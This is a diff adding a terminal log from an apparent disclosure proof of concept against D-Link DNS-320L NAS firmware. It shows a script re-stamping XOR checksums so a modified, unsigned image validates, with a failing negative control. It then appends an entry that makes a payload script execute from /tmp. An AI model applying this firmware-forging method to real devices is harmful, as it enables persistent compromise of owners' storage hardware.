@@ -1,0 +1,36 @@
+$ sha256sum DNS-320L_FW_v1.09b06.zip
+2e4b64890c503fe6e529e9de67c01bee245303d1fc8141d853239a42a628e86c
+$ sha256sum 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)'      # inner image, 45086592 bytes
+01f86363901b91b2d54bbc3f6212e58b27fd6c16acf3fd7cc2bffde2668ea214
+$ python3 poc/fw_image.py parse 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)'
+file size          : 45086592 (0x2AFF780)
+magic @0x30        : 55aa444e533332304c0055aa  (OK)
+id bytes @0x3C     : 00080b01
+section kernel    : off=0x00000080 len=0x002823D8 stored=0x38E0C398 computed=0x38E0C398 OK
+section ramdisk   : off=0x00282458 len=0x001AB5A8 stored=0x8CC78DE0 computed=0x8CC78DE0 OK
+section volume    : off=0x0042DA00 len=0x026CF800 stored=0x026CF000 computed=0x026CF000 OK
+section extra     : off=0x02AFD200 len=0x00002580 stored=0x12BCD038 computed=0x12BCD038 OK
+$ python3 poc/fw_image.py forge 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)' forged.img      # edit one uImage field, re-stamp the XOR words
+kernel uImage name: b'Linux-2.6.31.8' -> b'GLM-POC unsigned firmware'
+re-stamped XOR-32 checksums -> forged.img
+$ python3 poc/fw_image.py parse forged.img
+file size          : 45086592 (0x2AFF780)
+magic @0x30        : 55aa444e533332304c0055aa  (OK)
+id bytes @0x3C     : 00080b01
+section kernel    : off=0x00000080 len=0x002823D8 stored=0x02AE8A73 computed=0x02AE8A73 OK
+section ramdisk   : off=0x00282458 len=0x001AB5A8 stored=0x8CC78DE0 computed=0x8CC78DE0 OK
+section volume    : off=0x0042DA00 len=0x026CF800 stored=0x026CF000 computed=0x026CF000 OK
+section extra     : off=0x02AFD200 len=0x00002580 stored=0x12BCD038 computed=0x12BCD038 OK
+$ python3 poc/fw_image.py break 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)' broken.img      # negative control: same edit, checksum words NOT re-stamped
+checksums left UNCHANGED (negative control) -> broken.img
+section kernel    : off=0x00000080 len=0x002823D8 stored=0x38E0C398 computed=0x02AE8A73 BAD
+$ cmp -l 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)' forged.img | wc -l
+33
+$ cmp -l 'DLINK_DNS320L(LW).1.09b06(3.07.0111.2017)' forged.img | head -4    # cmp counts from 1: 65 = 0x20 first checksum word, 133 = 0x84 uImage header CRC
+      33 230 163
+      34 303 212
+      35 340 256
+      36  70   2
+$ python3 poc/fw_image.py addext forged.img ext.img /tmp poc.sh 755 1 poc/emu/payload/poc.sh
+extension entry: dir=/tmp name=poc.sh chmod=755 exec=1 payload=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/D-Link/DNS-320L__B02-02/poc/emu/payload/poc.sh (304 bytes appended)
+section kernel    : off=0x00000080 len=0x002823D8 stored=0x02AE8A73 computed=0x02AE8A73 OK
